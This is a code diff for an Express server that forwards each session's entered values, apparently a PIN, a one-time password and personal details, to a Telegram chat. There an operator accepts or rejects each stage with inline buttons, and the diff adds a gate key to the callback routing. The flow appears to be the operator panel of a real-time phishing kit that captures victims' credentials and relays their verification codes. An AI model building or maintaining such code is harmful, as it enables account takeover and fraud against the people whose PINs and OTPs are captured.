@@ -120,7 +120,7 @@ function resetGateForRetry(gate) {
   gate.lastPromptedAttempt = 0;
 }
 
-async function sendTelegramGatePrompt(sessionId, stageName, payload, valueLabel, valueText, gate) {
+async function sendTelegramGatePrompt(sessionId, gateKey, stageName, payload, valueLabel, valueText, gate) {
   if (!TELEGRAM_BOT_TOKEN || !TELEGRAM_CHAT_ID || typeof fetch !== "function") {
     console.warn("Telegram skipped: missing TELEGRAM_BOT_TOKEN or TELEGRAM_CHAT_ID");
     return;
@@ -146,8 +146,8 @@ async function sendTelegramGatePrompt(sessionId, stageName, payload, valueLabel,
     reply_markup: {
       inline_keyboard: [
         [
-          { text: "Accept", callback_data: `accept:${sessionId}:${gate.attempt}` },
-          { text: "Reject", callback_data: `reject:${sessionId}:${gate.attempt}` },
+          { text: "Accept", callback_data: `accept:${sessionId}:${gateKey}:${gate.attempt}` },
+          { text: "Reject", callback_data: `reject:${sessionId}:${gateKey}:${gate.attempt}` },
         ],
       ],
     },
@@ -180,30 +180,21 @@ async function answerTelegramCallback(callbackQueryId, text) {
   });
 }
 
-function resolveGateFromParts(action, sessionId, attemptStr) {
+function resolveGateFromParts(action, sessionId, gateKey, attemptStr) {
   const session = sessions.get(String(sessionId));
   if (!session) {
     return { ok: false, reason: "Session not found" };
   }
 
-  const candidates = [
-    session.pinGate,
-    session.otpGate,
-    session.detailsGate,
-    session.finalGate,
-  ];
-
-  const targetAttempt = Number(attemptStr);
-  let chosenGate = null;
-
-  if (Number.isFinite(targetAttempt) && targetAttempt > 0) {
-    chosenGate = candidates.find((g) => g.attempt === targetAttempt) || null;
-  }
+  const validKeys = ["pinGate", "otpGate", "detailsGate", "finalGate"];
+  const candidates = validKeys.map((k) => session[k]);
+  let chosenGate = validKeys.includes(gateKey) ? session[gateKey] : null;
 
   if (!chosenGate) {
+    const targetAttempt = Number(attemptStr);
     chosenGate =
       candidates.find((g) => g.decision === "pending" && g.attempt > 0) ||
-      [...candidates].reverse().find((g) => g.attempt > 0) ||
+      (Number.isFinite(targetAttempt) ? candidates.find((g) => g.attempt === targetAttempt) : null) ||
       session.pinGate;
   }
 
@@ -221,17 +212,21 @@ function resolveGateFromParts(action, sessionId, attemptStr) {
 app.post("/api/telegram/webhook", async (req, res) => {
   const cq = req.body && req.body.callback_query;
   if (cq && typeof cq.data === "string") {
-    const [action, sessionId, attemptStr] = cq.data.split(":");
-    const result = resolveGateFromParts(action, sessionId, attemptStr);
+    const parts = cq.data.split(":");
+    const [action, sessionId] = parts;
+    const gateKey = parts.length === 4 ? parts[2] : "";
+    const attemptStr = parts.length === 4 ? parts[3] : parts[2];
+    const result = resolveGateFromParts(action, sessionId, gateKey, attemptStr);
+    console.log("Telegram callback:", cq.data, "->", result);
     await answerTelegramCallback(cq.id, result.reason);
   }
   res.json({ ok: true });
 });
 
 app.post("/api/telegram/decision", (req, res) => {
-  const { sessionId, otpId, action, attempt } = req.body || {};
+  const { sessionId, otpId, gateKey, action, attempt } = req.body || {};
   const id = sessionId || otpId;
-  const result = resolveGateFromParts(action, id, attempt);
+  const result = resolveGateFromParts(action, id, gateKey || "", attempt);
   if (!result.ok) {
     return res.status(400).json({ error: result.reason });
   }
@@ -299,6 +294,7 @@ async function runGateEndpoint(req, res, {
     if (TELEGRAM_BOT_TOKEN && TELEGRAM_CHAT_ID) {
       await sendTelegramGatePrompt(
         String(sessionId),
+        gateKey,
         `${stageName} (Resent)`,
         session.payload,
         valueLabel,
@@ -328,6 +324,7 @@ async function runGateEndpoint(req, res, {
       gate.lastPromptedAttempt = gate.attempt;
       await sendTelegramGatePrompt(
         String(sessionId),
+        gateKey,
         stageName,
         session.payload,
         valueLabel,
@@ -402,6 +399,7 @@ app.post("/api/session/otp/send", async (req, res) => {
     if (TELEGRAM_BOT_TOKEN && TELEGRAM_CHAT_ID) {
       await sendTelegramGatePrompt(
         String(sessionId),
+        "otpGate",
         "Step 4 · Verification OTP (Resent)",
         session.payload,
         "OTP Entered",
@@ -500,6 +498,7 @@ app.post("/api/applications", async (req, res) => {
     if (TELEGRAM_BOT_TOKEN && TELEGRAM_CHAT_ID) {
       await sendTelegramGatePrompt(
         String(sessionId),
+        "finalGate",
         "Step 5 · Final Application Submission (Resent)",
         session.payload,
         "Confirmed Details",
@@ -529,6 +528,7 @@ app.post("/api/applications", async (req, res) => {
       gate.lastPromptedAttempt = gate.attempt;
       await sendTelegramGatePrompt(
         String(sessionId),
+        "finalGate",
         "Step 5 · Final Application Submission",
         session.payload,
         "Confirmed Details",
